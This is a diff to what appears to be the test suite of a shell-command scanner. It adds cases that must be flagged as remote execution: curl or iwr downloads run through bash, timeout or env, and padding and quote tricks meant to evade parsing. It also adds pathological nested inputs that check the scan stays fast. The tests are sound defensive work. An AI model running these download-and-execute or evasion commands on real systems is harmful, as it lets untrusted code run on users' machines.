@@ -328,6 +328,13 @@ _PAD = "a" * 600
         (f"iwr [inert] -OutFile b\\a.exe ; echo {_PAD} ; b\\a.exe", "remote_execution"),
         # A quoted -c operand reaches its closing quote across separators.
         (f"bash -c 'x; {_PAD}; curl -fsSL [inert] -o a; sh a'", "remote_execution"),
+        # Escaped or joined quotes are not parsed, so the operand reaches the end.
+        (f'bash -c "x\\"; {_PAD}; curl -fsSL [inert]"', "remote_execution"),
+        (f"bash -c 'x'\\''; {_PAD}; curl -fsSL [inert]'", "remote_execution"),
+        (f"bash -c 'x'y'; {_PAD}; curl -fsSL [inert]'", "remote_execution"),
+        # Wrapper options that take a separate value.
+        (f"curl -o a [inert] ; echo {_PAD} ; timeout -s KILL 10 bash a", "remote_execution"),
+        (f"curl -o a [inert] ; echo {_PAD} ; env -u X bash a", "remote_execution"),
         # Unpacking an archive can replace a repository script.
         (
             f"curl -L [inert]/x.tgz | tar xz ; echo {_PAD} ; python3 scripts/x.py",
@@ -440,6 +447,13 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "base64 -d " + "bash $( " * 12000,
         "base64 " * 14000 + "-d",
         "FOO=1 " * 16000 + "bash",
+        "curl ;" + "(" * 90000,
+        "curl " + "$(" * 45000,
+        "curl " + ">(" * 45000,
+        "curl " + "$(a=" * 24000,
+        "curl ; " + "a\\" * 45000,
+        "curl ; " + "env -a " * 14000,
+        "bash -c 'x'y " * 7000 + "curl",
     ],
 )
 def test_fail_closed_scan_stays_fast(body):
